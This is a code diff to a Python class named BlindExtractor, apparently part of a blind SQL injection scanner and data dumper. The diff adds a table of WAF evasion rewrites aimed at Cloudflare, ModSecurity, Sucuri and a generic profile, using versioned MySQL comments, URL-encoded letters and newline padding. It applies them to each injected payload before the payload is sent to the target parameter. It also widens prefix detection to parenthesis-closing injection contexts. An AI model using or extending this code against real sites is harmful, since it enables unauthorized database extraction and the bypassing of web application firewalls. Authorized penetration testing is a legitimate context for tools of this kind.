@@ -116,6 +116,9 @@ class BlindExtractor:
         self._col_concurrency = 6    # v5.0: Parallel columns per row
         self._adaptive_time_threshold = None  # v5.0: Auto-calibrated time threshold
         
+        # v7.0 Step 4: WAF evasion from scanner → dumper thread-through
+        self._waf_evasion = getattr(sqli, 'waf_evasion', '') or ''
+        
         # Parse URL & params
         self.base, self.params = scanner._parse_url(sqli.url)
         self.param = sqli.parameter
@@ -137,15 +140,22 @@ class BlindExtractor:
         self._false_len: Optional[int] = None
 
     def _parse_payload_context(self, payload: str) -> Tuple[str, str]:
-        """Extract quote/comment style from the original working payload."""
+        """Extract quote/comment style from the original working payload.
+        
+        v7.0 Step 4: Extended to detect parenthesis prefixes like '), ')), '))), "), "))
+        """
         # Detect quote style
         prefix = "'"
         suffix = "-- -"
         
         if payload:
-            # Check if payload starts with a quote
             stripped = payload.lstrip()
-            if stripped.startswith("'"):
+            
+            # v7.0: Check for parenthesis closers first (e.g. '))), ')), '), ")), "))
+            paren_match = re.match(r"""^(['"]?\)*)\s""", stripped)
+            if paren_match and ')' in (paren_match.group(1) or ''):
+                prefix = paren_match.group(1)
+            elif stripped.startswith("'"):
                 prefix = "'"
             elif stripped.startswith('"'):
                 prefix = '"'
@@ -164,6 +174,68 @@ class BlindExtractor:
         
         return prefix, suffix
 
+    # v7.0 Step 4: WAF evasion transformations for blind extraction queries
+    _WAF_EVASION_REPLACEMENTS = {
+        "generic": {
+            " AND ": "/*!50000AND*/",
+            " OR ": "/*!50000OR*/",
+            "SELECT ": "/*!50000SELECT*/ ",
+            "FROM ": "/*!50000FROM*/ ",
+            "WHERE ": "/*!50000WHERE*/ ",
+            "LIMIT ": "/*!50000LIMIT*/ ",
+            "SUBSTRING(": "SUBSTRING/*!*/(",
+            "ASCII(": "ASCII/*!*/(",
+            "IF(": "IF/*!*/(",
+            "SLEEP(": "SLEEP/*!*/(",
+            "BENCHMARK(": "BENCHMARK/*!*/(",
+            "information_schema.": "/*!50000information_schema*/.",
+            "GROUP_CONCAT": "GROUP_CONCAT/*!*/",
+        },
+        "cloudflare": {
+            " AND ": " /*!50000%41ND*/ ",
+            " OR ": " /*!50000%4FR*/ ",
+            "SELECT ": "/*!50000%53ELECT*/ ",
+            "FROM ": "/*!50000FROM*/ ",
+            "WHERE ": "/*!50000WHERE*/ ",
+            "SUBSTRING(": "SUBSTRING/*!*/(",
+            "information_schema.": "/*!50000information_schema*/.",
+        },
+        "modsecurity": {
+            " AND ": "%0aAND%0a",
+            " OR ": "%0aOR%0a",
+            "SELECT ": "SELECT%0a",
+            "FROM ": "FROM%0a",
+            "WHERE ": "WHERE%0a",
+            "information_schema.": "information_schema%0a.",
+        },
+        "sucuri": {
+            " AND ": " AND/**_**/ ",
+            "SELECT ": "SELECT/**_**/ ",
+            "information_schema.": "information_schema/**_**/.",
+        },
+    }
+
+    def _apply_waf_evasion(self, payload: str) -> str:
+        """Apply WAF-specific evasion to SQL payload keywords.
+        
+        v7.0 Step 4: Same pattern as union_dumper._apply_waf_evasion().
+        Only applied when scanner detected a WAF and passed evasion info.
+        """
+        if not self._waf_evasion:
+            return payload
+        
+        waf = self._waf_evasion.lower()
+        
+        # Try WAF-specific rules first, then fall back to generic
+        rules = self._WAF_EVASION_REPLACEMENTS.get(waf, {})
+        if not rules:
+            rules = self._WAF_EVASION_REPLACEMENTS.get("generic", {})
+        
+        for original, replacement in rules.items():
+            payload = payload.replace(original, replacement)
+        
+        return payload
+
     async def _init_baseline(self):
         """Measure baseline response for boolean detection."""
         if self._baseline_len is not None:
@@ -178,7 +250,13 @@ class BlindExtractor:
         self._false_len = len(false_body) if false_body else 0
 
     async def _inject_raw(self, payload: str) -> Tuple[str, float]:
-        """Inject a raw payload and return (body, elapsed)."""
+        """Inject a raw payload and return (body, elapsed).
+        
+        v7.0 Step 4: Applies WAF evasion to payload before injection.
+        """
+        # v7.0: Apply WAF evasion if scanner detected a WAF
+        payload = self._apply_waf_evasion(payload)
+        
         params = self.params.copy()
         params[self.param] = [f"{self.original}{payload}"]
         url = self.scanner._build_url(self.base, params)
